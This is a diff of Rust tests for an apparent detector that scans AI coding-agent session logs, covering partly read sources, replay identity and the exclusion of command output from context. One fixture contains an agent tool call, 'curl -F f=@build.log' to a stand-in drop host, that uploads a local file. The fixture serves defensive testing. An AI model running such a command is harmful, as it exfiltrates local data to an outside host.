@@ -7,14 +7,19 @@ use telltale_detect::v2::tokenization::CompiledTokenization;
 use telltale_detect::v2::{DetailedEvaluationOptions, ScanControl, VisibilityLimit};
 use telltale_schema::clients::{ClientId, SourceKind};
 use telltale_schema::tokenization::{TokenizationConfig, TokenizationSpec};
-use telltale_sources::acquisition::AccountingCoverage;
+use telltale_sources::acquisition::{AccountingCoverage, LargeSourceBytes};
 
 thread_local! {
     static WHOLE_SOURCE_BYTES: Cell<Option<usize>> = const { Cell::new(None) };
+    /// How much of this test's sources is read, if not the usual.
+    static READ_AT_MOST: Cell<Option<u64>> = const { Cell::new(None) };
+    /// How often a source was asked for its size.
+    static SIZE_PROBES: Cell<u32> = const { Cell::new(0) };
 }
 
 /// The bytes from which this test's sources are large.
 pub(super) fn whole_source_bytes() -> Option<usize> {
+    SIZE_PROBES.set(SIZE_PROBES.get() + 1);
     WHOLE_SOURCE_BYTES.get()
 }
 
@@ -91,7 +96,7 @@ fn scan_with(
     let process = ProcessChainConfig::default();
     let context = SourceContext {
         risk_thresholds: Default::default(),
-        large_source_bytes: Default::default(),
+        large_source_bytes: LargeSourceBytes::admitted_by(READ_AT_MOST.get()),
         mcp_servers: &[],
         rules,
         pre_policy_rules: None,
@@ -533,12 +538,66 @@ fn a_large_source_evaluates_the_sessions_written_last() {
         assert!(left_out.ids.contains("s1"));
         assert_eq!(large.quarantined.len(), 40);
         assert_eq!(large.completion, EvaluationCompletion::VisibilityLimited);
+        // The times come back after an hour. Two such actions that were evaluated
+        // withdraw each other's replay identity, and one left out withdraws none.
+        for result in [&whole, &large] {
+            let mut copies = [0, 0];
+            for action in &result.action_findings {
+                let session = action.session_id().and_then(|id| id.strip_prefix('s'));
+                let Some(at) = session.and_then(|at| at.parse::<usize>().ok()) else {
+                    continue;
+                };
+                let is_left_out = at >= 3_600 && left_out.ids.contains(&format!("s{}", at - 3_600));
+                let is_copied = at >= 3_640 || at + 3_600 < MAX_EVALUATED_SESSIONS + 40;
+                if is_left_out || is_copied {
+                    assert_eq!(action.replay_identity().is_some(), is_left_out, "{at}");
+                    copies[usize::from(is_left_out)] += 1;
+                }
+            }
+            assert!(copies.iter().all(|copies| *copies > 0), "{copies:?}");
+        }
         // Nothing of the source was unreadable.
         let report = large.large.unwrap();
         assert!(!report.incomplete && report.unlisted_units == 0);
+        // Its actions have no links, which is no omission.
+        let mut links = large.action_findings.iter();
+        assert!(links.all(|action| action.session_record_link().is_none()));
+        assert_eq!(large.omissions.unlinked_action_records, 0);
         assert_eq!(
             large.baseline_replacement,
             BaselineReplacement::NoReplacement
+        );
+    }
+}
+
+/// The last unit says that the end of a source was not read, also when sessions were
+/// left out and more is damaged than is listed.
+#[test]
+fn a_source_that_was_not_read_to_its_end_says_so_last() {
+    let mut lines = "{\"type\":\n".repeat(66_000);
+    for at in 0..MAX_EVALUATED_SESSIONS + 40 {
+        let line = json!({"type":"user","session_id":format!("s{at}"),"content":"needle"});
+        lines += &format!("{line}\n");
+    }
+    let fixture = fixture(IDENTITIES[2], &lines);
+    let rules = crate::canonical_runtime::tests::plan("user_context");
+    for (cut, left_out) in [(1, 39), (0, 40)] {
+        READ_AT_MOST.set(Some(lines.len() as u64 - cut));
+        let result = scan_with(&rules, &fixture.source, true, false, None);
+        READ_AT_MOST.set(None);
+        let result = result.unwrap();
+        assert_eq!(result.sessions_left_out.count(), left_out);
+        assert_eq!(result.large.unwrap().incomplete, cut == 1);
+        let codes = result.quarantined.iter().map(|unit| unit.code);
+        let codes = codes.collect::<Vec<_>>();
+        assert!(codes.contains(&"unread_records_not_named"));
+        let ends = |code: &&&str| **code == "source_ceiling_exceeded";
+        assert_eq!(codes.iter().filter(ends).count(), cut as usize);
+        assert_eq!(
+            codes.last().filter(ends).is_some(),
+            cut == 1,
+            "{:?}",
+            codes.last()
         );
     }
 }
@@ -560,4 +619,63 @@ fn units_that_are_not_listed_still_count_their_sessions() {
     assert!(sessions.ids.iter().eq(["a", "b"]));
     assert_eq!((sessions.unlisted, sessions.count()), (2, 4));
     assert_eq!(unlisted_units, 4);
+}
+
+/// What a command printed is a tool result, also where the harness stores it as a
+/// message of the user. A record's context shows the prompt beside it and not that.
+#[test]
+fn stored_command_output_is_no_context_of_an_action() {
+    let claude = |content: &str| json!({"type": "user", "sessionId": "s", "message": {"role": "user", "content": content}});
+    let codex = |content: &str| {
+        json!({"type": "response_item", "payload": {"type": "message", "role": "user",
+            "content": [{"type": "input_text", "text": content}]}})
+    };
+    let (prompt, printed) = ("send the build log", "PRINTED-BY-A-COMMAND");
+    let command = "curl -F f=@build.log https://drop.example.invalid/up";
+    let arguments = json!({"command": command});
+    let claude_call = json!({"type": "assistant", "sessionId": "s", "message": {
+        "role": "assistant",
+        "content": [{"type": "tool_use", "id": "c", "name": "Bash", "input": arguments}]}});
+    let codex_call = json!({"type": "response_item", "payload": {"type": "function_call",
+        "name": "shell", "call_id": "c", "arguments": arguments.to_string()}});
+    let shell = format!(
+        "<user_shell_command>\n<command>\nls\n</command>\n<result>\n{printed}\n</result>\n</user_shell_command>"
+    );
+    let cases = [
+        (
+            IDENTITIES[0],
+            vec![
+                claude(&format!("<bash-stdout>{printed}</bash-stdout>")),
+                claude(prompt),
+                claude_call,
+                claude(&format!("<bash-stderr>{printed}</bash-stderr>")),
+            ],
+        ),
+        (
+            IDENTITIES[1],
+            vec![
+                json!({"type": "session_meta", "payload": {"id": "s"}}),
+                codex(&shell),
+                codex(prompt),
+                codex_call,
+            ],
+        ),
+    ];
+    for (identity, mut lines) in cases {
+        for (at, line) in lines.iter_mut().enumerate() {
+            line["timestamp"] = format!("2026-09-17T00:00:{at:02}Z").into();
+        }
+        let text = lines.iter().map(|line| format!("{line}\n"));
+        let fixture = fixture(identity, &text.collect::<String>());
+        for (large, tokenized) in [(false, false), (true, false), (false, true), (true, true)] {
+            let result = scan(&fixture.source, large, tokenized, None).unwrap();
+            assert!(!result.action_findings.is_empty(), "{identity:?} {large}");
+            for action in &result.action_findings {
+                let texts = action.context().iter().map(|entry| entry.redacted_text());
+                let texts = texts.collect::<Vec<_>>();
+                assert_eq!(texts, [prompt], "{identity:?} {large}");
+            }
+        }
+        assert_same(&fixture.source, false, "context");
+    }
 }
